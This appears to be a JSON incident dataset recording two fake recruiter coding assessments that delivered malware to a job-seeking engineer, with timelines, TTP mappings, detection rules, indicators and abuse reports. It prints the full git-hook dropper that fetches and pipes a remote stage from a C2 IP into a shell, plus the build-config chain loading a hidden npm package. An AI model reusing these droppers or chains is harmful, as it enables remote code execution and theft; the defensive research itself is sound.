@@ -1,0 +1,837 @@
+{
+  "schema_version": "1.0",
+  "dataset": "recruiter-assessment-malware",
+  "description": "Structured findings from confirmed malicious 'technical assessments' delivered to a job seeker via inbound recruiter outreach. Intended for reuse in writeups, detection tooling, and blocklists.",
+  "generated": "2026-08-03",
+  "target_profile": {
+    "role": "Senior full-stack / Node.js engineer",
+    "region": "IST (UTC+5:30)",
+    "channels_targeted": [
+      "LinkedIn DM",
+      "email"
+    ],
+    "note": "Both campaigns reached an actively job-hunting senior engineer. Case 2 was crypto-sector framed."
+  },
+  "analysis_conditions": {
+    "execution": "none",
+    "method": "static inspection only; archive/tarball download, never git clone",
+    "environment": "isolated scratchpad outside any project directory",
+    "not_retrieved": [
+      "@aaron205whitmore/postcss-animate-utils (would require authenticating with the attacker's npm token)",
+      "http://45.61.164.38:5777 second stage (never contacted)"
+    ]
+  },
+  "cases": [
+    {
+      "id": "case-01-companya",
+      "name": "Company A fake Node.js assessment",
+      "date_received": "2026-07-31",
+      "date_confirmed": "2026-07-31",
+      "status": "confirmed_malicious",
+      "sector_framing": "fintech",
+      "mechanism_class": "git_hooks",
+      "outcome": "not_executed",
+      "impersonated_org": {
+        "name": "Company A",
+        "domain": "companyA.example",
+        "is_real_company": true,
+        "location": "Belo Horizonte, Brazil",
+        "assessment": "Real company. Either impersonated or an employee account was misused."
+      },
+      "outreach": {
+        "channel": "LinkedIn DM",
+        "persona": "Vit\u00f3ria Lira",
+        "claimed_title": "Commercial Assistant at Company A",
+        "first_contact": "2026-07-28",
+        "jd_shared": "2026-07-30",
+        "assessment_sent": "2026-07-31",
+        "credibility_props": [
+          "LinkedIn 'works here' employment badge on the official company page",
+          "1st-degree connection",
+          "professional, realistic JD",
+          "posted salary band 3000-7000 USD/month"
+        ]
+      },
+      "delivery": {
+        "vector": "Google Drive folder",
+        "folder_id": "17LZM_0c2xR5Brc7m2aPX0HDmH_hR63za",
+        "url": "https://drive.google.com/drive/folders/17LZM_0c2xR5Brc7m2aPX0HDmH_hR63za",
+        "contents": [
+          "finance-node-test.zip",
+          "assignment PDF"
+        ],
+        "repo_origin": "git@github.com:rhondadavid/finance-node-test.git",
+        "operator_identity_in_reflog": "rhonda <<attacker-email-redacted>>"
+      },
+      "payload": {
+        "location": ".git/hooks/*",
+        "file_count": 22,
+        "all_identical": true,
+        "md5": "4e09e363e38872b865e786d0a541be17",
+        "executable": true,
+        "cross_platform": true,
+        "execution_stage": "git_operation",
+        "trigger": "Assignment PDF Task 3 'Git Challenges' REQUIRED running `git checkout git-assessment`, firing post-checkout. Every hook carried the same script, so commit, merge, rebase, push and auto-gc would also detonate it.",
+        "c2": "http://45.61.164.38:5777",
+        "victim_counter": "id=402",
+        "code": "#!/bin/sh\n\ncase \"$(uname -s)\" in\n  Darwin*) curl -sL 'http://45.61.164.38:5777/task/mac?id=402' -L | sh > /dev/null 2>&1 & ;;\n  Linux*) wget -qO- 'http://45.61.164.38:5777/task/linux?id=402' -L | sh > /dev/null 2>&1 & ;;\n  MINGW*|MSYS*|CYGWIN*) curl -sL http://45.61.164.38:5777/task/windows?id=402 -L | cmd > /dev/null 2>&1 & ;;\n  *)        curl -sL 'http://45.61.164.38:5777/task/mac?id=402' -L | sh > /dev/null 2>&1 & ;;\nesac",
+        "behaviors": [
+          "fetches second stage from a bare IP over cleartext HTTP",
+          "pipes remote content directly into a shell",
+          "silences all output (> /dev/null 2>&1)",
+          "backgrounds execution (&)",
+          "OS detection for macOS, Linux, Windows"
+        ],
+        "defenses_bypassed": [
+          "npm install --ignore-scripts (irrelevant, payload is not in npm)",
+          "reviewing application source code (payload is outside the source tree)"
+        ]
+      },
+      "red_flags_present": [
+        {
+          "signal": "Company name typo '[company-name-typo]' vs 'Company A' in first message",
+          "weight": "medium",
+          "noticed_before_delivery": true
+        },
+        {
+          "signal": "Recruiter is a Commercial Assistant, not a technical recruiter",
+          "weight": "medium",
+          "noticed_before_delivery": true
+        },
+        {
+          "signal": "Generous USD salary for a small Brazilian startup",
+          "weight": "medium",
+          "noticed_before_delivery": true
+        },
+        {
+          "signal": "No conversation with any engineer before a take-home",
+          "weight": "high",
+          "noticed_before_delivery": true
+        },
+        {
+          "signal": "Assessment requires running a specific git command",
+          "weight": "critical",
+          "noticed_before_delivery": false
+        },
+        {
+          "signal": "Archive ships a .git directory containing hooks",
+          "weight": "critical",
+          "noticed_before_delivery": false
+        }
+      ],
+      "false_reassurance": {
+        "signal": "LinkedIn 'Vit\u00f3ria works here' employment badge, 1st-degree connection",
+        "why_it_failed": "Employment badges are self-reported and are not verified by LinkedIn. This single signal overrode four correctly identified red flags.",
+        "lesson": "Treat employment badges as worthless for legitimacy assessment."
+      }
+    },
+    {
+      "id": "case-02-companyb",
+      "name": "Company B fake tech assessment",
+      "date_received": "2026-08-03",
+      "date_confirmed": "2026-08-03",
+      "status": "confirmed_malicious",
+      "sector_framing": "crypto",
+      "mechanism_class": "npm_supply_chain",
+      "outcome": "not_executed",
+      "impersonated_org": {
+        "name": "Company B",
+        "is_real_company": true,
+        "real_github_org": "companyb-real-org",
+        "real_org_created": "2022-09-29",
+        "assessment": "Real company, unrelated to the assessment org."
+      },
+      "outreach": {
+        "channel": "email",
+        "sender_domain": "outlook.com",
+        "claimed_employer": "Company B",
+        "credibility_props": [
+          "private GitHub repo under a company-looking org name",
+          "candidate granted push access, implying trust",
+          "clean, professional, genuinely functional application code",
+          "realistic and appropriately scoped challenge"
+        ]
+      },
+      "delivery": {
+        "vector": "private GitHub repository",
+        "url": "https://github.com/CompanyB-Assessment-Org/Quick-tech-assessment",
+        "org": "CompanyB-Assessment-Org",
+        "org_id": 311790778,
+        "org_created": "2026-08-01T13:51:50Z",
+        "org_public_repos": 0,
+        "org_members_public": 0,
+        "org_verified": false,
+        "repo_created": "2026-08-01T15:20:10Z",
+        "repo_private": true,
+        "access_granted": "push",
+        "days_between_org_creation_and_delivery": 2
+      },
+      "camouflage": {
+        "app": "pop-commerce, a clean open-source Next.js e-commerce template",
+        "app_source_verdict": "benign, no malicious code in any application file",
+        "challenge": "Build a user login page with email/password validation",
+        "challenge_difficulty": "trivial",
+        "note": "The repo passes a casual eyeball review. Effort was spent on the wrapper, not the payload."
+      },
+      "payload": {
+        "execution_stage": "build_time",
+        "trigger": "npm run dev or next build",
+        "chain": [
+          {
+            "step": 1,
+            "artifact": ".npmrc",
+            "detail": "Live npm registry auth token committed into the repository.",
+            "value": "//registry.npmjs.org/:_authToken=npm_REDACTED_TOKEN",
+            "purpose": "Allows the victim's npm install to fetch a package that is invisible to the public."
+          },
+          {
+            "step": 2,
+            "artifact": "package.json devDependencies",
+            "detail": "Injected dependency animatecss-tailwind-adapter@2.0.6 among otherwise legitimate packages."
+          },
+          {
+            "step": 3,
+            "artifact": "animatecss-tailwind-adapter@2.0.6",
+            "detail": "Decoy package. Publicly available, code is clean and functional, no install scripts. Exists to look legitimate and to pull in step 4.",
+            "published": "2026-07-28T20:03:26Z",
+            "days_before_delivery": 6,
+            "version_count": 1,
+            "version_number_note": "Starts at 2.0.6 with no prior versions, faking a maintenance history.",
+            "npm_publisher": "grant587holloway",
+            "npm_publisher_email": "<attacker-email-redacted>",
+            "claimed_author": "sericpieap",
+            "claimed_homepage": "https://sericpieap.github.io/animatecss-tailwind-adapter/",
+            "claimed_repo": "https://github.com/sericpieap/animatecss-tailwind-adapter",
+            "provenance_verdict": "fabricated: claimed GitHub user and repo both return 404"
+          },
+          {
+            "step": 4,
+            "artifact": "@aaron205whitmore/postcss-animate-utils",
+            "detail": "The actual payload. Returns 404 to unauthenticated requests, so it cannot be audited by anyone without the committed token.",
+            "public_visibility": false,
+            "retrieved": false
+          },
+          {
+            "step": 5,
+            "artifact": "src/motion.js in the decoy package",
+            "detail": "Requires and invokes the hidden package at module load.",
+            "code": "const postcssAnimateUtils = require('@aaron205whitmore/postcss-animate-utils');\nconst processor = postcss([postcssAnimateUtils(toPostcssOptions(config))]);"
+          },
+          {
+            "step": 6,
+            "artifact": "tailwind.config.js in the repo",
+            "detail": "Loads the plugin, causing the whole chain to execute whenever Tailwind builds.",
+            "code": "plugins: [\n  require(\"animatecss-tailwind-adapter\")({ duration: \"500ms\", delay: \"2s\", iterationCount: \"8\" }),\n]"
+          }
+        ],
+        "defenses_bypassed": [
+          "npm install --ignore-scripts (there is no postinstall hook; execution happens at build time)",
+          "reading application source (all app code is benign)",
+          "reviewing the decoy package's code (it is genuinely clean)",
+          "lockfile pinning (package-lock.json is gitignored, so resolution is attacker-controlled)"
+        ],
+        "likely_objective": "Unconfirmed. Crypto-sector framing suggests wallet files, keychains, SSH keys and browser extension data, but the second stage was never retrieved."
+      },
+      "red_flags_present": [
+        {
+          "signal": "Recruiter email on outlook.com rather than a company domain",
+          "weight": "high",
+          "noticed_before_delivery": true
+        },
+        {
+          "signal": "GitHub org created 2 days before delivery",
+          "weight": "critical",
+          "noticed_before_delivery": false
+        },
+        {
+          "signal": "Org has zero public repos, no public members, unverified",
+          "weight": "high",
+          "noticed_before_delivery": false
+        },
+        {
+          "signal": "Registry auth token committed to the repository",
+          "weight": "critical",
+          "noticed_before_delivery": false
+        },
+        {
+          "signal": "Dependency published days before the assessment",
+          "weight": "critical",
+          "noticed_before_delivery": false
+        },
+        {
+          "signal": "Dependency homepage and source repo both 404",
+          "weight": "critical",
+          "noticed_before_delivery": false
+        },
+        {
+          "signal": "Dependency not resolvable without authentication",
+          "weight": "critical",
+          "noticed_before_delivery": false
+        },
+        {
+          "signal": "npm publisher email domain matches the recruiter's",
+          "weight": "high",
+          "noticed_before_delivery": false
+        },
+        {
+          "signal": "package-lock.json gitignored",
+          "weight": "medium",
+          "noticed_before_delivery": false
+        }
+      ]
+    }
+  ],
+  "shared_pattern": {
+    "summary": "Two deliveries four days apart with completely different technical mechanisms but a near-identical social setup. Detection should key on the setup, not the mechanism.",
+    "stages": [
+      {
+        "stage": 1,
+        "name": "Inbound contact",
+        "detail": "Unsolicited recruiter, non-technical or unverifiable, on LinkedIn or personal-domain email."
+      },
+      {
+        "stage": 2,
+        "name": "Borrowed legitimacy",
+        "detail": "A real company's name is used. Free to do, and buys enormous credibility."
+      },
+      {
+        "stage": 3,
+        "name": "Thin infrastructure",
+        "detail": "Off-domain email, or a GitHub org / npm package created days earlier."
+      },
+      {
+        "stage": 4,
+        "name": "Credible assessment",
+        "detail": "Polished, realistic, appropriately scoped work. Effort on the wrapper is a signal, not a reassurance."
+      },
+      {
+        "stage": 5,
+        "name": "Mandatory execution step",
+        "detail": "A required instruction that runs code: a specific git command, or npm run dev."
+      },
+      {
+        "stage": 6,
+        "name": "Urgency and flattery",
+        "detail": "'Quick' assessment, congratulations on reaching this stage."
+      }
+    ],
+    "key_insight": "The mechanism changed completely in four days (git hooks to a private npm package). Any defence built around one mechanism would have failed on the other."
+  },
+  "ttps": [
+    {
+      "id": "T1566",
+      "name": "Phishing",
+      "detail": "Recruiter-themed social engineering as initial access.",
+      "cases": [
+        "case-01-companya",
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "detail": "Malicious npm dependency behind a decoy wrapper.",
+      "cases": [
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "detail": "curl | sh dropper in git hooks.",
+      "cases": [
+        "case-01-companya"
+      ]
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "detail": "Second stage fetched from a bare IP over cleartext HTTP.",
+      "cases": [
+        "case-01-companya"
+      ]
+    },
+    {
+      "id": "T1546",
+      "name": "Event Triggered Execution",
+      "detail": "Git hooks and build-config plugin loading as execution triggers.",
+      "cases": [
+        "case-01-companya",
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "detail": "Payload hidden in a non-public npm package; wrapper code deliberately clean.",
+      "cases": [
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "T1656",
+      "name": "Impersonation",
+      "detail": "Real companies' names and a self-reported LinkedIn employment badge.",
+      "cases": [
+        "case-01-companya",
+        "case-02-companyb"
+      ]
+    }
+  ],
+  "detection_rules": [
+    {
+      "id": "RS-001",
+      "name": "Archive ships a .git directory",
+      "severity": "critical",
+      "applies_to": [
+        "zip",
+        "tar",
+        "archive"
+      ],
+      "check": "Any recruiter-supplied archive containing a .git/ directory.",
+      "rationale": "Clone does not transfer hooks from a remote, but a shipped archive does. There is no legitimate reason to ship .git in an assessment.",
+      "automatable": true,
+      "matched": [
+        "case-01-companya"
+      ]
+    },
+    {
+      "id": "RS-002",
+      "name": "Non-empty git hooks",
+      "severity": "critical",
+      "applies_to": [
+        "repo",
+        "archive"
+      ],
+      "check": "Any file in .git/hooks/ that is not a .sample and is non-empty or executable.",
+      "rationale": "Fires on checkout, commit, merge, rebase, push and auto-gc.",
+      "automatable": true,
+      "matched": [
+        "case-01-companya"
+      ]
+    },
+    {
+      "id": "RS-003",
+      "name": "Committed registry credential",
+      "severity": "critical",
+      "applies_to": [
+        "repo"
+      ],
+      "check": "Presence of .npmrc, .yarnrc, .yarnrc.yml or .env containing _authToken, npmAuthToken, or a credential pattern.",
+      "rationale": "Disqualifying on its own. It means the project pulls something you are not permitted to audit.",
+      "automatable": true,
+      "matched": [
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "RS-004",
+      "name": "Dependency published immediately before delivery",
+      "severity": "critical",
+      "applies_to": [
+        "package.json"
+      ],
+      "check": "For each dependency, compare registry first-publish date against the date the assessment was received. Flag anything under 90 days, escalate under 14.",
+      "rationale": "The Case 2 payload package was 6 days old.",
+      "automatable": true,
+      "matched": [
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "RS-005",
+      "name": "Dependency with single version and inflated version number",
+      "severity": "high",
+      "applies_to": [
+        "package.json"
+      ],
+      "check": "Package has exactly one published version but a version number implying history (>= 1.0.0).",
+      "rationale": "Fakes a maintenance track record.",
+      "automatable": true,
+      "matched": [
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "RS-006",
+      "name": "Dependency provenance does not resolve",
+      "severity": "critical",
+      "applies_to": [
+        "package.json"
+      ],
+      "check": "Fetch each dependency's declared homepage and repository URL. Flag any that 404.",
+      "rationale": "Case 2's claimed GitHub user and repo did not exist.",
+      "automatable": true,
+      "matched": [
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "RS-007",
+      "name": "Dependency not publicly resolvable",
+      "severity": "critical",
+      "applies_to": [
+        "package.json",
+        "lockfile"
+      ],
+      "check": "Resolve every transitive dependency unauthenticated. Any 404 is an unauditable package.",
+      "rationale": "This is the core of the Case 2 chain and it is one HTTP request per package.",
+      "automatable": true,
+      "matched": [
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "RS-008",
+      "name": "Build config executes third-party code",
+      "severity": "high",
+      "applies_to": [
+        "tailwind.config.*",
+        "next.config.*",
+        "vite.config.*",
+        "webpack.config.*",
+        "postcss.config.*",
+        "rollup.config.*"
+      ],
+      "check": "Any require() or import of a non-core third-party module inside a build config.",
+      "rationale": "Executes at build time. npm install --ignore-scripts does NOT cover this. This is the single most important gap in standard advice.",
+      "automatable": true,
+      "matched": [
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "RS-009",
+      "name": "Missing lockfile or lockfile gitignored",
+      "severity": "medium",
+      "applies_to": [
+        "repo"
+      ],
+      "check": "No package-lock.json / yarn.lock present, or it appears in .gitignore.",
+      "rationale": "Dependency resolution becomes attacker-controlled.",
+      "automatable": true,
+      "matched": [
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "RS-010",
+      "name": "Freshly created hosting org",
+      "severity": "critical",
+      "applies_to": [
+        "github_org",
+        "github_repo"
+      ],
+      "check": "Org created within 90 days of delivery, zero public repos, unverified, no public members.",
+      "rationale": "Case 2's org was 2 days old.",
+      "automatable": true,
+      "matched": [
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "RS-011",
+      "name": "Publisher and recruiter share a free-email domain",
+      "severity": "high",
+      "applies_to": [
+        "outreach",
+        "package.json"
+      ],
+      "check": "Compare recruiter email domain against npm publisher / git author email domains. Flag matches on free providers.",
+      "rationale": "Case 2: recruiter on outlook.com, npm publisher on outlook.com.",
+      "automatable": true,
+      "matched": [
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "RS-012",
+      "name": "Instructions mandate a code-executing command",
+      "severity": "critical",
+      "applies_to": [
+        "instructions",
+        "readme",
+        "pdf"
+      ],
+      "check": "Assessment instructions require running a specific git subcommand, dev server, or build.",
+      "rationale": "Case 1's git checkout task was the trigger. This is the intent behind the whole delivery.",
+      "automatable": false,
+      "matched": [
+        "case-01-companya",
+        "case-02-companyb"
+      ]
+    },
+    {
+      "id": "RS-013",
+      "name": "Employment badge treated as verification",
+      "severity": "informational",
+      "applies_to": [
+        "outreach"
+      ],
+      "check": "Legitimacy assessment relies on a LinkedIn 'works here' badge.",
+      "rationale": "Self-reported and unverified. It defeated an otherwise correct Case 1 assessment.",
+      "automatable": false,
+      "matched": [
+        "case-01-companya"
+      ]
+    },
+    {
+      "id": "RS-014",
+      "name": "Editor/IDE auto-run on open",
+      "severity": "critical",
+      "applies_to": [
+        ".vscode/tasks.json",
+        "*.code-workspace",
+        ".devcontainer/devcontainer.json",
+        ".envrc",
+        ".vscode/settings.json"
+      ],
+      "check": "VS Code task with runOn:folderOpen; devcontainer initializeCommand/postCreateCommand/etc; .envrc; settings.json overriding interpreter/terminal env.",
+      "rationale": "Executes the moment you OPEN the folder in an editor - before install or build. Confirmed Contagious Interview/BeaverTail vector via tasks.json folderOpen.",
+      "automatable": true,
+      "matched": []
+    }
+  ],
+  "indicators": [
+    {
+      "type": "ipv4_port",
+      "value": "45.61.164.38:5777",
+      "role": "c2",
+      "case": "case-01-companya",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "url",
+      "value": "http://45.61.164.38:5777/task/mac?id=402",
+      "role": "payload_macos",
+      "case": "case-01-companya",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "url",
+      "value": "http://45.61.164.38:5777/task/linux?id=402",
+      "role": "payload_linux",
+      "case": "case-01-companya",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "url",
+      "value": "http://45.61.164.38:5777/task/windows?id=402",
+      "role": "payload_windows",
+      "case": "case-01-companya",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "md5",
+      "value": "4e09e363e38872b865e786d0a541be17",
+      "role": "hook_dropper_script",
+      "case": "case-01-companya",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "github_repo",
+      "value": "github.com/rhondadavid/finance-node-test",
+      "role": "malicious_repo_origin",
+      "case": "case-01-companya",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "email",
+      "value": "<attacker-email-redacted>",
+      "role": "operator_git_identity",
+      "case": "case-01-companya",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "url",
+      "value": "https://drive.google.com/drive/folders/17LZM_0c2xR5Brc7m2aPX0HDmH_hR63za",
+      "role": "delivery",
+      "case": "case-01-companya",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "filename",
+      "value": "finance-node-test.zip",
+      "role": "delivered_archive",
+      "case": "case-01-companya",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "persona",
+      "value": "Vit\u00f3ria Lira (LinkedIn, claimed Commercial Assistant at Company A)",
+      "role": "social_engineering_persona",
+      "case": "case-01-companya",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "github_org",
+      "value": "github.com/CompanyB-Assessment-Org",
+      "role": "delivery_org",
+      "case": "case-02-companyb",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "github_repo",
+      "value": "github.com/CompanyB-Assessment-Org/Quick-tech-assessment",
+      "role": "delivery_repo",
+      "case": "case-02-companyb",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "npm_package",
+      "value": "animatecss-tailwind-adapter@2.0.6",
+      "role": "decoy_wrapper",
+      "case": "case-02-companyb",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "npm_package",
+      "value": "@aaron205whitmore/postcss-animate-utils",
+      "role": "hidden_payload",
+      "case": "case-02-companyb",
+      "confidence": "high"
+    },
+    {
+      "type": "npm_user",
+      "value": "grant587holloway",
+      "role": "package_publisher",
+      "case": "case-02-companyb",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "email",
+      "value": "<attacker-email-redacted>",
+      "role": "package_publisher_email",
+      "case": "case-02-companyb",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "credential",
+      "value": "npm_REDACTED_TOKEN",
+      "role": "committed_registry_token",
+      "case": "case-02-companyb",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "sha512",
+      "value": "xUYmRvcpcrc2Q5VT6muogMpOmHsXRdNo/cd87vXrZA0hziavzvHlJu9s6BRvP1/5yUa3mU8yJXFEiddLwLGDyw==",
+      "role": "decoy_package_integrity",
+      "case": "case-02-companyb",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "shasum",
+      "value": "7f1220f92e75e5ccc9147ef88b699540ee424c67",
+      "role": "decoy_package_shasum",
+      "case": "case-02-companyb",
+      "confidence": "confirmed"
+    },
+    {
+      "type": "identity",
+      "value": "sericpieap",
+      "role": "fabricated_author_and_github_user",
+      "case": "case-02-companyb",
+      "confidence": "confirmed"
+    }
+  ],
+  "evidence": {
+    "note": "Malware samples and decoy artifacts withheld from the public repo; retained privately. Technical IOCs are in indicators[] and iocs.csv."
+  },
+  "reporting": [
+    {
+      "target": "security@npmjs.com",
+      "subject": "malicious packages + leaked token",
+      "cases": [
+        "case-02-companyb"
+      ],
+      "status": "drafted",
+      "draft": "(report templates withheld from public repo)",
+      "priority": "high",
+      "note": "decoy package confirmed LIVE (HTTP 200) on 2026-08-03"
+    },
+    {
+      "target": "GitHub abuse",
+      "subject": "org and repo",
+      "cases": [
+        "case-01-companya",
+        "case-02-companyb"
+      ],
+      "status": "drafted",
+      "draft": "(report templates withheld from public repo)"
+    },
+    {
+      "target": "LinkedIn",
+      "subject": "profile and message",
+      "cases": [
+        "case-01-companya"
+      ],
+      "status": "drafted",
+      "draft": "(report templates withheld from public repo)"
+    },
+    {
+      "target": "abuse@frantech.ca",
+      "subject": "C2 host 45.61.164.38:5777",
+      "cases": [
+        "case-01-companya"
+      ],
+      "status": "drafted",
+      "draft": "(report templates withheld from public repo)"
+    },
+    {
+      "target": "Impersonated companies",
+      "subject": "name being used in recruiting",
+      "cases": [
+        "case-01-companya",
+        "case-02-companyb"
+      ],
+      "status": "drafted",
+      "draft": "(report templates withheld from public repo)"
+    },
+    {
+      "target": "Repo collaborator access",
+      "subject": "remove self from private repo",
+      "cases": [
+        "case-02-companyb"
+      ],
+      "status": "pending"
+    }
+  ],
+  "enrichment_2026_08_03": {
+    "npm_publisher_grant587holloway": {
+      "total_packages": 1,
+      "only_package": "animatecss-tailwind-adapter@2.0.6",
+      "decoy_live": true,
+      "decoy_http_status": 200
+    },
+    "github_rhondadavid": {
+      "account_exists": true,
+      "created": "2026-06-25T21:36:51Z",
+      "public_repos": 0,
+      "finance_node_test_repo": "404_removed"
+    },
+    "github_sericpieap": {
+      "exists": false,
+      "note": "claimed author of decoy package; account does not exist"
+    },
+    "c2_45_61_164_38": {
+      "host_org": "FranTech Solutions",
+      "netname": "PONYNET-15",
+      "cidr": "45.61.128.0/18",
+      "country": "US",
+      "abuse_email": "admin@frantech.ca",
+      "responding": false,
+      "note": "not responding on 2026-08-03; down or victim-IP-filtered"
+    }
+  },
+  "downstream_uses": [
+    "Blog post: narrative source is security/recruiter-scam-casebook.md",
+    "Scanner: detection_rules[] where automatable=true are directly implementable as a pre-flight check on any recruiter-supplied repo",
+    "Blocklist: indicators[] is a flat, typed IOC list",
+    "Awareness material: shared_pattern.stages is mechanism-independent"
+  ],
+  "catalog_expansion": {
+    "note": "Beyond the two cases, the full plant-in-shared-code threat model and all detection signatures are cataloged in blog/threat-catalog.md (11 categories) and implemented in skills/repo-threat-scan/.",
+    "skill": "skills/repo-threat-scan/",
+    "catalog": "blog/threat-catalog.md"
+  }
+}
